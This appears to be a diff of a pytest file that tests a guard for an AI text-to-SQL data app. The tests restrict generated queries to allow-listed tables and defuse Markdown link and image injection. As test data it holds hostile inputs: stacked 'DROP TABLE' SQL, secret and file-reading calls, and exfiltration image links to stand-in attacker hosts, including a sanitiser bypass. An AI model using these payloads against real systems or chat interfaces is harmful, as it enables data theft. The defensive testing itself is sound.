@@ -171,7 +171,17 @@ def test_user_key_hashes_the_proxy_identity_and_falls_back_to_the_session():
     assert guard.user_key(None, "s1") == "s:s1"
 
 
-# ---------------------------------------------------------------- what Genie ran
+# ---------------------------------------------------------------- what Genie ran (allow-list, D-034)
+
+ALLOWED = config.ALLOWED_TABLES
+
+
+def test_allowed_tables_are_the_genie_space_tables():
+    import json
+
+    space = json.loads((pathlib.Path(__file__).resolve().parents[1] / "genie" / "space.json").read_text())
+    assert config.GENIE_TABLES == space["tables"]
+    assert ALLOWED == {f"workspace.{t}" for t in space["tables"]}
 
 
 @pytest.mark.parametrize(
@@ -179,55 +189,93 @@ def test_user_key_hashes_the_proxy_identity_and_falls_back_to_the_session():
     [
         "SELECT school_year, total_enrollment FROM workspace.gold.state_year_enrollment ORDER BY 1",
         "WITH t AS (SELECT * FROM `workspace`.`gold`.`division_year_enrollment`) SELECT * FROM t",
-        "-- totals\nSELECT COUNT(*) FROM workspace.gold.school_year_profile WHERE lea_name ILIKE '%fairfax%'",
+        "-- totals\nSELECT COUNT(*) FROM workspace.gold.school_year_profile WHERE school_name ILIKE '%fax%'",
+        "SELECT a.x FROM workspace.gold.division_year_grade AS a "
+        "JOIN workspace.gold.division_year_enrollment b ON a.leaid = b.leaid",
+        "SELECT * FROM gold.state_year_enrollment",  # schema.table: the session catalog
+        "SELECT EXTRACT(YEAR FROM current_date()) AS y FROM workspace.gold.state_year_enrollment",
+        "SELECT TRIM(BOTH ' ' FROM school_name) FROM workspace.gold.school_year_profile",
+        "SELECT * FROM workspace.gold.state_year_enrollment WHERE note = 'FROM ops.app_events; x'",
+        "WITH a AS (SELECT 1 AS x), b AS (SELECT * FROM a) SELECT * FROM b",
+        "SELECT * FROM VALUES (1), (2) AS t(x)",
         "SELECT 1;",
         "",
     ],
 )
-def test_gold_reads_pass(sql):
-    assert not guard.reads_outside_gold(sql)
+def test_published_reads_are_shown(sql):
+    assert guard.query_problem(sql, ALLOWED) == ""
+    assert not guard.reads_outside_gold(sql, ALLOWED)
 
 
 @pytest.mark.parametrize(
-    "sql",
+    "sql, reason",
     [
-        "SELECT question FROM workspace.ops.app_events",
-        "SELECT * FROM `ops`.`app_events`",
-        "SELECT * FROM app_events",
-        "SELECT * FROM workspace.silver.school_year",
-        "SELECT * FROM bronze.ccd_enrollment",
-        "SELECT * FROM workspace.information_schema.tables",
-        "SELECT * FROM system.access.audit",
-        "SELECT * FROM read_files('/Volumes/workspace/bronze/raw/urban')",
-        "SELECT secret('scope', 'key')",
-        "DELETE FROM workspace.gold.state_year_enrollment",
-        "INSERT INTO workspace.gold.dataset_info VALUES (1)",
-        "SELECT 1; DROP TABLE workspace.gold.dataset_info",
-        "/* hide */ UPDATE workspace.gold.dataset_info SET x = 1",
+        ("SELECT * FROM other_catalog.private.customer_records", "not a published table"),  # outside review
+        (
+            "SELECT * FROM csv.`/Volumes/workspace/ops/app_event_files/2026-12-02/`",
+            "file path",
+        ),  # outside review
+        ("SELECT * FROM json.`/Volumes/workspace/ops/app_event_files/`", "file path"),
+        ("SELECT * FROM read_files('/Volumes/workspace/bronze/raw/urban')", "file, network or secret"),
+        ("SELECT secret('scope', 'key')", "file, network or secret"),
+        ("SELECT * FROM range(10)", "function range"),
+        ("SELECT question FROM workspace.ops.app_events", "not a published table"),
+        ("SELECT * FROM `ops`.`app_events`", "not a published table"),
+        ("SELECT * FROM app_events", "not a published table"),
+        ("SELECT * FROM workspace.gold.dataset_info", "not a published table"),  # gold, but not in the space
+        ("SELECT * FROM workspace.silver.school_year", "not a published table"),
+        ("SELECT * FROM workspace.information_schema.tables", "not a published table"),
+        ("SELECT * FROM workspace.gold.division_year_grade g, workspace.ops.app_events e", "app_events"),
+        (
+            "SELECT * FROM workspace.gold.division_year_grade "
+            "JOIN workspace.silver.school_year USING (leaid)",
+            "silver",
+        ),
+        ("SELECT * FROM (SELECT * FROM `workspace`.`ops`.`app_events`)", "app_events"),
+        (
+            "SELECT * FROM gold.state_year_enrollment WHERE leaid IN (SELECT leaid FROM ops.run_log)",
+            "run_log",
+        ),
+        ("WITH x AS (SELECT * FROM system.access.audit) SELECT * FROM x", "system.access.audit"),
+        ("DELETE FROM workspace.gold.state_year_enrollment", "not a read query"),
+        ("INSERT INTO workspace.gold.dataset_info VALUES (1)", "not a read query"),
+        ("SELECT 1; DROP TABLE workspace.gold.dataset_info", "more than one statement"),
+        ("/* hide */ UPDATE workspace.gold.dataset_info SET x = 1", "not a read query"),
     ],
 )
-def test_anything_else_is_withheld(sql):
-    assert guard.reads_outside_gold(sql)
+def test_anything_else_is_withheld_with_a_reason(sql, reason):
+    problem = guard.query_problem(sql, ALLOWED)
+    assert reason in problem, problem
+    assert guard.reads_outside_gold(sql, ALLOWED)
 
 
-# ---------------------------------------------------------------- showing text
+# ---------------------------------------------------------------- showing text (plain text, D-034)
 
 
-def test_safe_markdown_keeps_formatting_but_drops_images_and_links():
-    text = (
-        "**Fairfax** had 188,887 students.\n\n- one\n- two\n\n"
-        "![x](https://evil.example/p.png?d=secret) [click here](https://evil.example) "
-        "<https://evil.example/a> see https://evil.example/b and www.evil.example\n"
-        "[ref]: https://evil.example/c\n![y][ref]"
-    )
-    out = guard.safe_markdown(text)
-    assert "**Fairfax** had 188,887 students." in out and "- one" in out
-    assert "](" not in out and "![" not in out and "[ref]:" not in out and "<https" not in out
-    assert "click here" in out
-    assert "`https://evil.example/b`" in out and "`www.evil.example`" in out
+def test_plain_text_drops_bold_markers_and_nothing_else():
+    assert guard.plain_text("In 2024-25, **17.22%** were Asian.") == "In 2024-25, 17.22% were Asian."
+    hostile = "![a [b] c](//attacker.example/pixel) [x](https://e.example) <img src=x>"
+    assert guard.plain_text(hostile) == hostile  # shown by st.text, which renders no Markdown or HTML
+    assert guard.plain_text(None) == ""
 
 
-def test_safe_markdown_leaves_plain_questions_alone():
-    question = "How many students did Fairfax County have in 2019-20?"
-    assert guard.safe_markdown(question) == question
-    assert guard.safe_markdown(None) == ""
+@pytest.mark.parametrize(
+    "label",
+    [
+        "![a [b] c](//attacker.example/pixel)",  # the outside review's bypass of the old sanitiser
+        "![x](https://attacker.example/p.png?d=1)",
+        "[click](https://attacker.example)",
+        "**bold** _it_ `code` :red[x] $x$",
+    ],
+)
+def test_escaped_labels_contain_no_live_markdown(label):
+    escaped = guard.escape_markdown(label)
+    unescaped = [
+        ch for i, ch in enumerate(escaped) if ch in "![]()*_`:$" and (i == 0 or escaped[i - 1] != "\\")
+    ]
+    assert unescaped == []
+    assert escaped.replace("\\", "") == label.replace("\\", "")
+
+
+def test_ordinary_questions_survive_escaping_readably():
+    assert guard.escape_markdown("How many students in Fairfax?") == "How many students in Fairfax?"
